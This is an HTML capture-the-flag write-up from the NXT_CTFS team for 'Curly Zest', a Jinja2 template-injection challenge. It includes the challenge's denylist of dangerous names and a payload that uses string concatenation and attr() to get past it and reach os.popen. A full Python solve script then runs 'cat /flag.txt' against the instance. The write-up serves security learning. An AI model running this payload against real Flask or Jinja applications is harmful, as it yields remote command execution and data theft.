@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Curly Zest · L3m0n CTF 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="An SSTI denylist is beaten with ~ concatenation and bracket-based attribute access, reaching os.popen through a class named _wrap_close, on a service with per-worker session keys." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/l3m0n-ctf-2026.html">l3m0n-ctf-2026</a> <span aria-hidden="true">/</span> <span>curly-zest</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Curly Zest <span class="page-sub">Jinja SSTI via bracket access, no dot notation</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">L3m0n{2a90402f81f8f2f471f6f03acdded4e6}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<p>Live Flask webstore only, no handout. <code>POST /order {item_id, customer_name}</code>
+stores the order in a signed session cookie and redirects to <code>/note</code>.
+<code>POST /note {note}</code> compiles the note as a template and renders it on
+<code>/confirmation</code>. The description says the note is &quot;personalized&quot; with
+<code>{{ customer_name }}</code> and <code>{{ item }}</code>, and that submissions are &quot;scanned
+for anything sketchy.&quot; Jinja plus a filter is this event&#39;s house style by
+now.</p>
+
+<details class="wu-spoiler">
+      <summary>Hint</summary>
+      <div class="wu-spoiler-body"><p>Dot notation isn&#39;t the only way to reach an attribute in Jinja. Bracket
+access falls back to <code>getattr()</code> too - and brackets take a <em>string</em>.</p>
+</div>
+    </details>
+<h2 id="recon"><a class="wu-anchor" href="#recon" aria-hidden="true">#</a>Recon</h2>
+<p><code>{{7*7}}</code> in the note renders <code>49</code> on <code>/confirmation</code>: unsandboxed Jinja2
+SSTI, no sandbox env. The scanner is a case-insensitive substring denylist
+on the raw request body, recovered from <code>/app/app.py</code> after getting code
+execution:</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">DENYLIST = [<span class="hljs-string">&quot;{%&quot;</span>, <span class="hljs-string">&quot;__&quot;</span>, <span class="hljs-string">&quot;class&quot;</span>, <span class="hljs-string">&quot;mro&quot;</span>, <span class="hljs-string">&quot;subclasses&quot;</span>, <span class="hljs-string">&quot;base&quot;</span>, <span class="hljs-string">&quot;import&quot;</span>,</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">            <span class="hljs-string">&quot;system&quot;</span>, <span class="hljs-string">&quot;popen&quot;</span>, <span class="hljs-string">&quot;eval&quot;</span>, <span class="hljs-string">&quot;exec&quot;</span>, <span class="hljs-string">&quot;config&quot;</span>, <span class="hljs-string">&quot;self&quot;</span>, <span class="hljs-string">&quot;request&quot;</span>,</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">            <span class="hljs-string">&quot;globals&quot;</span>, <span class="hljs-string">&quot;builtins&quot;</span>, <span class="hljs-string">&quot;lipsum&quot;</span>, <span class="hljs-string">&quot;cycler&quot;</span>, <span class="hljs-string">&quot;joiner&quot;</span>, <span class="hljs-string">&quot;namespace&quot;</span>]</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">...</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">rendered = jinja2.Template(text).render(          <span class="hljs-comment"># NOT SandboxedEnvironment</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    customer_name=..., item=..., order_id=...)</span></span></code></pre>
+      
+    </figure><p>It never parses Jinja - it only looks for literal substrings. Two Jinja
+features defeat that outright:</p>
+<ul>
+<li><code>~</code> string concatenation builds any blocked word at render time, so the
+request body never contains it contiguously.</li>
+<li><code>[]</code> bracket access falls back to <code>getattr()</code>, so a dynamically built
+attribute name string works where dot notation would need a static
+identifier.</li>
+</ul>
+<h2 id="building-the-chain-without-saying-the-forbidden-words"><a class="wu-anchor" href="#building-the-chain-without-saying-the-forbidden-words" aria-hidden="true">#</a>Building the chain without saying the forbidden words</h2>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">''|attr(('_'~'_')~'cl'~'ass'~('_'~'_'))              -&gt; &lt;class 'str'&gt;
+  |attr(('_'~'_')~'m'~'ro'~('_'~'_'))|last            -&gt; &lt;class 'object'&gt;
+  |attr(('_'~'_')~'sub'~'cl'~'ass'~'es'~('_'~'_'))()  -&gt; 529 classes</code></pre>
+      
+    </figure><p>Pick the class named <code>_wrap_close</code> (it lives in the <code>os</code> module), read its
+<code>__init__.__globals__</code>, and call <code>popen</code> - also assembled as <code>&#39;po&#39;~&#39;pen&#39;</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">jinja</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-jinja">{{ (''|attr(...class...)|attr(...mro...)|last|attr(...subclasses...)()
+    |selectattr(...name...,'equalto','_wrap_close')
+    |first|attr(...init...)|attr(...globals...))[('po'~'pen')]('cat /flag.txt').read() }}</code></pre>
+      
+    </figure><p><code>/flag.txt</code> is a symlink to <code>/tmp/.flag_real</code> and returns the flag.</p>
+
+<div class="wu-tabs" id="wu-tabs-11">
+      
+      <div class="wu-tabs-nav" role="tablist"><button type="button" class="wu-tab is-current" role="tab" aria-selected="true" id="wu-tabs-11-tab-0" aria-controls="wu-tabs-11-panel-0" data-tab="0">Decoys</button><button type="button" class="wu-tab" role="tab" aria-selected="false" id="wu-tabs-11-tab-1" aria-controls="wu-tabs-11-panel-1" data-tab="1">Real</button></div>
+      <div class="wu-tabs-body"><div class="wu-tabpanel is-current" role="tabpanel" id="wu-tabs-11-panel-0" aria-labelledby="wu-tabs-11-tab-0" data-tab="0"><p><code>os.environ</code> dumped through the same globals dict has no <code>FLAG</code> in it.
+<code>/app/flag.txt</code> and <code>/app/.decoy-tmp-flag</code> both exist and both resolve to
+<code>L3m0n{bbbb...}</code> / <code>L3m0n{cccc...}</code>.</p>
+</div><div class="wu-tabpanel" role="tabpanel" id="wu-tabs-11-panel-1" aria-labelledby="wu-tabs-11-tab-1" data-tab="1"><p><code>/flag.txt</code> at the filesystem root is a symlink to <code>/tmp/.flag_real</code>,
+written by the entrypoint and readable by the app&#39;s uid.</p>
+</div></div>
+    </div>
+
+<div class="wu-admon wu-admon-pitfall">
+      <p class="wu-admon-h">Pitfall</p>
+      <p>Two infra quirks ate real time on this one, and neither is a bug in the
+reasoning:</p>
+<ul>
+<li>Instance TTL is about 15 minutes. Past that, every request returns
+&quot;Instance not found&quot; - restart the instancer rather than debug your own
+payload.</li>
+<li><code>app.secret_key</code> falls back to <code>secrets.token_hex(32)</code> when
+<code>SESSION_SECRET</code> is unset, so <strong>each gunicorn worker signs with a
+different key</strong>. A request that lands on a different worker than the
+one that signed your cookie silently redirects to <code>/</code> with no error.
+The order -&gt; note -&gt; confirmation flow fails roughly half the time and
+has to be retried as a whole sequence, not resumed mid-way.</li>
+<li>The app also rate-limits 30 note submissions per IP per 60s
+(<code>429 Too many attempts, slow down</code>) - retry loops need to be gentle,
+not aggressive.</li>
+</ul>
+
+    </div>
+
+<details class="wu-spoiler">
+      <summary>Show the full solve script</summary>
+      <div class="wu-spoiler-body"><figure class="wu-code is-collapsible" data-lines="56">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">#!/usr/bin/env python3</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;Curly Zest - Jinja2 SSTI through a naive substring denylist.</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-string">Chain:</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-string">  &#x27;&#x27;|attr(&#x27;__class__&#x27;)             -&gt; &lt;class &#x27;str&#x27;&gt;</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-string">  .__mro__|last                    -&gt; &lt;class &#x27;object&#x27;&gt;</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-string">  .__subclasses__()                -&gt; 529 classes</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-string">  select class named &#x27;_wrap_close&#x27; (os module)</span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-string">  .__init__.__globals__[&#x27;popen&#x27;](&#x27;cat /flag.txt&#x27;).read() -&gt; flag</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-keyword">import</span> re, sys, time</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"><span class="hljs-keyword">import</span> requests</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc">CLS = <span class="hljs-string">&quot;(&#x27;_&#x27;~&#x27;_&#x27;)~&#x27;cl&#x27;~&#x27;ass&#x27;~(&#x27;_&#x27;~&#x27;_&#x27;)&quot;</span></span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc">MRO = <span class="hljs-string">&quot;(&#x27;_&#x27;~&#x27;_&#x27;)~&#x27;m&#x27;~&#x27;ro&#x27;~(&#x27;_&#x27;~&#x27;_&#x27;)&quot;</span></span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc">SUBS = <span class="hljs-string">&quot;(&#x27;_&#x27;~&#x27;_&#x27;)~&#x27;sub&#x27;~&#x27;cl&#x27;~&#x27;ass&#x27;~&#x27;es&#x27;~(&#x27;_&#x27;~&#x27;_&#x27;)&quot;</span></span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">NAME = <span class="hljs-string">&quot;(&#x27;_&#x27;~&#x27;_&#x27;)~&#x27;name&#x27;~(&#x27;_&#x27;~&#x27;_&#x27;)&quot;</span></span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">INIT = <span class="hljs-string">&quot;(&#x27;_&#x27;~&#x27;_&#x27;)~&#x27;init&#x27;~(&#x27;_&#x27;~&#x27;_&#x27;)&quot;</span></span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc">GLOB = <span class="hljs-string">&quot;(&#x27;_&#x27;~&#x27;_&#x27;)~&#x27;gl&#x27;~&#x27;obals&#x27;~(&#x27;_&#x27;~&#x27;_&#x27;)&quot;</span></span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc">POPN = <span class="hljs-string">&quot;(&#x27;po&#x27;~&#x27;pen&#x27;)&quot;</span></span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc">B = <span class="hljs-string">&quot;&#x27;&#x27;|attr(%s)|attr(%s)|last|attr(%s)()&quot;</span> % (CLS, MRO, SUBS)</span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc">G = <span class="hljs-string">&quot;(%s|selectattr(%s,&#x27;equalto&#x27;,&#x27;_wrap_close&#x27;)|first|attr(%s)|attr(%s))&quot;</span> % (</span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc">    B, NAME, INIT, GLOB)</span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">payload</span>(<span class="hljs-params">cmd</span>):</span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc">    <span class="hljs-keyword">return</span> <span class="hljs-string">&quot;{{ %s[%s](%r).read() }}&quot;</span> % (G, POPN, cmd)</span></span>
+<span class="wu-line" data-line="29"><span class="wu-ln">29</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="30"><span class="wu-ln">30</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="31"><span class="wu-ln">31</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">run</span>(<span class="hljs-params">base, text, tries=<span class="hljs-number">40</span></span>):</span></span>
+<span class="wu-line" data-line="32"><span class="wu-ln">32</span><span class="wu-lc">    <span class="hljs-string">&quot;&quot;&quot;One order -&gt; note -&gt; confirmation flow. Different gunicorn workers sign</span></span></span>
+<span class="wu-line" data-line="33"><span class="wu-ln">33</span><span class="wu-lc"><span class="hljs-string">    sessions with different random secrets, so a cookie can land on a worker</span></span></span>
+<span class="wu-line" data-line="34"><span class="wu-ln">34</span><span class="wu-lc"><span class="hljs-string">    that cannot read it -&gt; silent redirect to &#x27;/&#x27;. Retry the whole flow.&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="35"><span class="wu-ln">35</span><span class="wu-lc">    base = base.rstrip(<span class="hljs-string">&quot;/&quot;</span>)</span></span>
+<span class="wu-line" data-line="36"><span class="wu-ln">36</span><span class="wu-lc">    <span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(tries):</span></span>
+<span class="wu-line" data-line="37"><span class="wu-ln">37</span><span class="wu-lc">        s = requests.Session()</span></span>
+<span class="wu-line" data-line="38"><span class="wu-ln">38</span><span class="wu-lc">        a = s.post(base + <span class="hljs-string">&quot;/order&quot;</span>,</span></span>
+<span class="wu-line" data-line="39"><span class="wu-ln">39</span><span class="wu-lc">                    data={<span class="hljs-string">&quot;item_id&quot;</span>: <span class="hljs-string">&quot;lz-classic&quot;</span>, <span class="hljs-string">&quot;customer_name&quot;</span>: <span class="hljs-string">&quot;Alice&quot;</span>},</span></span>
+<span class="wu-line" data-line="40"><span class="wu-ln">40</span><span class="wu-lc">                    allow_redirects=<span class="hljs-literal">False</span>, timeout=<span class="hljs-number">20</span>)</span></span>
+<span class="wu-line" data-line="41"><span class="wu-ln">41</span><span class="wu-lc">        <span class="hljs-keyword">if</span> a.status_code != <span class="hljs-number">302</span> <span class="hljs-keyword">or</span> a.headers.get(<span class="hljs-string">&quot;location&quot;</span>) != <span class="hljs-string">&quot;/note&quot;</span>:</span></span>
+<span class="wu-line" data-line="42"><span class="wu-ln">42</span><span class="wu-lc">            <span class="hljs-keyword">continue</span></span></span>
+<span class="wu-line" data-line="43"><span class="wu-ln">43</span><span class="wu-lc">        b = s.post(base + <span class="hljs-string">&quot;/note&quot;</span>, data={<span class="hljs-string">&quot;note&quot;</span>: text},</span></span>
+<span class="wu-line" data-line="44"><span class="wu-ln">44</span><span class="wu-lc">                    allow_redirects=<span class="hljs-literal">False</span>, timeout=<span class="hljs-number">20</span>)</span></span>
+<span class="wu-line" data-line="45"><span class="wu-ln">45</span><span class="wu-lc">        <span class="hljs-keyword">if</span> b.status_code != <span class="hljs-number">302</span> <span class="hljs-keyword">or</span> b.headers.get(<span class="hljs-string">&quot;location&quot;</span>) != <span class="hljs-string">&quot;/confirmation&quot;</span>:</span></span>
+<span class="wu-line" data-line="46"><span class="wu-ln">46</span><span class="wu-lc">            time.sleep(<span class="hljs-number">1.5</span>)</span></span>
+<span class="wu-line" data-line="47"><span class="wu-ln">47</span><span class="wu-lc">            <span class="hljs-keyword">continue</span></span></span>
+<span class="wu-line" data-line="48"><span class="wu-ln">48</span><span class="wu-lc">        c = s.get(base + <span class="hljs-string">&quot;/confirmation&quot;</span>, timeout=<span class="hljs-number">20</span>)</span></span>
+<span class="wu-line" data-line="49"><span class="wu-ln">49</span><span class="wu-lc">        <span class="hljs-keyword">return</span> c.text</span></span>
+<span class="wu-line" data-line="50"><span class="wu-ln">50</span><span class="wu-lc">    <span class="hljs-keyword">raise</span> SystemExit(<span class="hljs-string">&quot;gave up after retries&quot;</span>)</span></span>
+<span class="wu-line" data-line="51"><span class="wu-ln">51</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="52"><span class="wu-ln">52</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="53"><span class="wu-ln">53</span><span class="wu-lc">base = sys.argv[<span class="hljs-number">1</span>]</span></span>
+<span class="wu-line" data-line="54"><span class="wu-ln">54</span><span class="wu-lc">out = run(base, payload(<span class="hljs-string">&quot;cat /flag.txt&quot;</span>))</span></span>
+<span class="wu-line" data-line="55"><span class="wu-ln">55</span><span class="wu-lc">m = re.search(<span class="hljs-string">r&quot;L3m0n\{[0-9a-f]{32}\}&quot;</span>, out)</span></span>
+<span class="wu-line" data-line="56"><span class="wu-ln">56</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;FLAG:&quot;</span>, m.group(<span class="hljs-number">0</span>) <span class="hljs-keyword">if</span> m <span class="hljs-keyword">else</span> out[:<span class="hljs-number">400</span>])</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+44 lines" data-less="show less">+44 lines</button>
+    </figure></div>
+    </details>
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#recon">Recon</a></li><li><a href="#building-the-chain-without-saying-the-forbidden-words">Building the chain without saying the forbidden words</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="restricted-node.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Restricted Node</span></a>
+    <a class="wu-pager-link wu-pager-next" href="adaptivesockpuppet.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">AdaptiveSockpuppet</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
